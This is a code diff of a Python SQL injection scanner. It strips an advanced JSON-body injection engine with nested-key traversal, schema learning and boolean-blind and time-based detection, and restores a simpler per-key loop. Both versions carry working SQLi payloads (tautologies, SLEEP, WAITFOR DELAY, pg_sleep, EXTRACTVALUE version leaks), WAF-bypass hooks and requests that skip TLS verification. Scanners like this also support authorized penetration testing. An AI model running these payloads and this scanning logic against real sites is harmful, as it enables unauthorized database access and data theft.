@@ -89,40 +89,6 @@ SESSION_COOKIE_PATTERNS = [
 B3_NAMES = {"x-b3-traceid", "x-b3-spanid", "x-b3-parentspanid", "x-b3-sampled", "x-b3-flags", "b3"}
 
 
-def _set_nested(obj, key_path: str, value):
-    """Set a value in a nested dict/list by dot/bracket path.
-    
-    Examples:
-        _set_nested(d, "user.name", "evil")
-        _set_nested(d, "items[0]", "evil")
-        _set_nested(d, "user.addresses[1].city", "evil")
-    """
-    import re as _re
-    parts = _re.split(r'\.(?![^\[]*\])', key_path)
-    current = obj
-    for i, part in enumerate(parts):
-        # Check for array index: "items[0]"
-        bracket = _re.match(r'^(.+?)\[(\d+)\]$', part)
-        if bracket:
-            dict_key = bracket.group(1)
-            arr_idx = int(bracket.group(2))
-            if i == len(parts) - 1:
-                if dict_key and isinstance(current, dict):
-                    current[dict_key][arr_idx] = value
-                elif isinstance(current, list):
-                    current[arr_idx] = value
-            else:
-                if dict_key and isinstance(current, dict):
-                    current = current[dict_key][arr_idx]
-                elif isinstance(current, list):
-                    current = current[arr_idx]
-        else:
-            if i == len(parts) - 1:
-                current[part] = value
-            else:
-                current = current[part]
-
-
 class SQLiScanner:
     """SQL injection vulnerability scanner with cookie/header/POST injection."""
 
@@ -1770,43 +1736,21 @@ class SQLiScanner:
 
     async def test_json_body_injection(self, url: str, session: aiohttp.ClientSession,
                                         waf_name: str = None) -> List[SQLiResult]:
-        """Test JSON body parameter injection — v5.0 deep injection engine.
+        """Test JSON body parameter injection.
         
-        Supports:
-        - Error-based, boolean-blind, and time-based detection
-        - Nested object injection (key.subkey traversal)
-        - Array injection (numeric index probing)
-        - Schema learning from initial response
+        Many modern APIs accept JSON bodies. Tests each key for SQLi.
         """
         import json as json_module
         results = []
         
-        # Error-based payloads
-        error_payloads = [
+        # Standard JSON payloads to test
+        json_test_payloads = [
             "'",
             "' OR '1'='1",
             "1 OR 1=1",
+            "' AND SLEEP(3)-- -",
             "1' AND '1'='1",
-            "\\",
-            "' AND EXTRACTVALUE(1,CONCAT(0x7e,version()))-- -",
-            "') OR ('1'='1",
         ]
-        
-        # Boolean-blind payloads (true/false pair)
-        boolean_pairs = [
-            ("' AND '1'='1'-- -", "' AND '1'='2'-- -"),
-            ("1 AND 1=1", "1 AND 1=2"),
-            ("' OR 1=1-- -", "' OR 1=2-- -"),
-        ]
-        
-        # Time-based payloads
-        time_payloads = [
-            ("' AND SLEEP({delay})-- -", "mysql"),
-            ("'; WAITFOR DELAY '0:0:{delay}'-- -", "mssql"),
-            ("' AND pg_sleep({delay})-- -", "postgresql"),
-            ("1; SELECT CASE WHEN 1=1 THEN SLEEP({delay}) END-- -", "mysql"),
-        ]
-        time_delay = getattr(self, 'time_delay', 3)
         
         # Common JSON body shapes to test
         json_bodies = [
@@ -1826,166 +1770,45 @@ class SQLiScanner:
             "Accept": "application/json",
         }
         
-        # v5.0: Try to learn JSON schema from an initial GET/POST to the endpoint
-        try:
-            async with self.semaphore:
-                async with session.get(
-                    url, headers=headers, allow_redirects=True, ssl=False,
-                    proxy=self.proxy, timeout=aiohttp.ClientTimeout(total=10)
-                ) as resp:
-                    ct = resp.headers.get("Content-Type", "")
-                    if "json" in ct:
-                        try:
-                            learned = await resp.json(content_type=None)
-                            if isinstance(learned, dict) and learned:
-                                # Use learned schema as a test body
-                                json_bodies.insert(0, {
-                                    k: (str(v) if not isinstance(v, (dict, list)) else v)
-                                    for k, v in learned.items()
-                                })
-                        except Exception:
-                            pass
-        except Exception:
-            pass
-        
-        def _iter_keys(obj, prefix=""):
-            """Yield (key_path, parent_dict, key) for all injectable positions."""
-            if isinstance(obj, dict):
-                for k, v in obj.items():
-                    path = f"{prefix}.{k}" if prefix else k
-                    yield path, obj, k
-                    if isinstance(v, dict):
-                        yield from _iter_keys(v, path)
-                    elif isinstance(v, list):
-                        for i, item in enumerate(v):
-                            arr_path = f"{path}[{i}]"
-                            if isinstance(item, dict):
-                                yield from _iter_keys(item, arr_path)
-                            else:
-                                yield arr_path, v, i
-        
-        async def _send_json(body_dict, timeout_sec=10):
-            """Send JSON POST, return (body_text, elapsed_ms)."""
-            import time as _t
-            try:
-                async with self.semaphore:
-                    t0 = _t.monotonic()
-                    async with session.post(
-                        url, json=body_dict, headers=headers,
-                        allow_redirects=True, ssl=False, proxy=self.proxy,
-                        timeout=aiohttp.ClientTimeout(total=timeout_sec)
-                    ) as resp:
-                        body = await resp.text(errors="ignore")
-                    elapsed = (_t.monotonic() - t0) * 1000
-                return body, elapsed
-            except asyncio.TimeoutError:
-                return None, timeout_sec * 1000
-            except Exception:
-                return None, 0
-        
-        import copy
-        
         for json_body in json_bodies:
-            for key_path, parent, key in _iter_keys(json_body):
-                original_val = parent[key]
-                
-                # === Error-based ===
-                for payload in error_payloads:
-                    test_body = copy.deepcopy(json_body)
-                    # Navigate to the right parent in the copy
-                    _set_nested(test_body, key_path, str(original_val) + payload)
-                    
-                    if waf_name:
-                        bypasses = self._apply_waf_bypass(payload, waf_name)
-                        _set_nested(test_body, key_path, str(original_val) + bypasses[0])
-                    
-                    body, _ = await _send_json(test_body)
-                    if not body:
-                        continue
-                    
-                    dbms = self._detect_dbms(body)
-                    if dbms:
-                        result = SQLiResult(
-                            url=url,
-                            parameter=f"JSON:{key_path}",
-                            vulnerable=True,
-                            injection_type="error",
-                            dbms=dbms,
-                            technique="JSON body injection (error-based)",
-                            payload_used=f'{key_path}={payload}',
-                            confidence=0.85,
-                            injection_point="post",
-                        )
-                        logger.info(f"JSON body SQLi (error)! {url} key={key_path} dbms={dbms}")
-                        results.append(result)
-                        break
-                
-                if results:
-                    break
-                
-                # === Boolean-blind ===
-                for true_payload, false_payload in boolean_pairs:
-                    test_true = copy.deepcopy(json_body)
-                    test_false = copy.deepcopy(json_body)
-                    _set_nested(test_true, key_path, str(original_val) + true_payload)
-                    _set_nested(test_false, key_path, str(original_val) + false_payload)
-                    
-                    body_true, _ = await _send_json(test_true)
-                    body_false, _ = await _send_json(test_false)
-                    
-                    if body_true and body_false and body_true != body_false:
-                        # Confirm: get baseline
-                        baseline = copy.deepcopy(json_body)
-                        body_base, _ = await _send_json(baseline)
+            for key in json_body:
+                for payload in json_test_payloads:
+                    try:
+                        test_body = json_body.copy()
+                        test_body[key] = str(test_body[key]) + payload
                         
-                        if body_base and (body_true == body_base or body_false == body_base):
+                        if waf_name:
+                            bypasses = self._apply_waf_bypass(payload, waf_name)
+                            test_body[key] = str(json_body[key]) + bypasses[0]
+                        
+                        async with self.semaphore:
+                            async with session.post(
+                                url, json=test_body, headers=headers,
+                                allow_redirects=True, ssl=False, proxy=self.proxy
+                            ) as resp:
+                                body = await resp.text(errors="ignore")
+                        
+                        dbms = self._detect_dbms(body)
+                        if dbms:
                             result = SQLiResult(
                                 url=url,
-                                parameter=f"JSON:{key_path}",
+                                parameter=f"JSON:{key}",
                                 vulnerable=True,
-                                injection_type="boolean",
-                                dbms="unknown",
-                                technique="JSON body injection (boolean-blind)",
-                                payload_used=f'{key_path}={true_payload}',
-                                confidence=0.70,
+                                injection_type="error",
+                                dbms=dbms,
+                                technique=f"JSON body injection",
+                                payload_used=f'{key}={payload}',
+                                confidence=0.85,
                                 injection_point="post",
                             )
-                            logger.info(f"JSON body SQLi (boolean)! {url} key={key_path}")
+                            logger.info(f"JSON body SQLi! {url} key={key} dbms={dbms}")
                             results.append(result)
-                            break
-                
+                            break  # Found for this key, move to next body
+                    except Exception as e:
+                        logger.debug(f"JSON injection error: {e}")
+                        continue
                 if results:
-                    break
-                
-                # === Time-based ===
-                for time_payload_tpl, tdbms in time_payloads:
-                    payload = time_payload_tpl.format(delay=time_delay)
-                    test_body = copy.deepcopy(json_body)
-                    _set_nested(test_body, key_path, str(original_val) + payload)
-                    
-                    _, elapsed = await _send_json(test_body, timeout_sec=time_delay + 10)
-                    
-                    if elapsed >= time_delay * 1000 * 0.8:
-                        # Confirm with a second attempt
-                        _, elapsed2 = await _send_json(test_body, timeout_sec=time_delay + 10)
-                        if elapsed2 >= time_delay * 1000 * 0.8:
-                            result = SQLiResult(
-                                url=url,
-                                parameter=f"JSON:{key_path}",
-                                vulnerable=True,
-                                injection_type="time",
-                                dbms=tdbms,
-                                technique="JSON body injection (time-based)",
-                                payload_used=f'{key_path}={payload}',
-                                confidence=0.75,
-                                injection_point="post",
-                            )
-                            logger.info(f"JSON body SQLi (time)! {url} key={key_path} dbms={tdbms}")
-                            results.append(result)
-                            break
-                
-                if results:
-                    break
+                    break  # Found in this body shape
             if results:
                 break
         
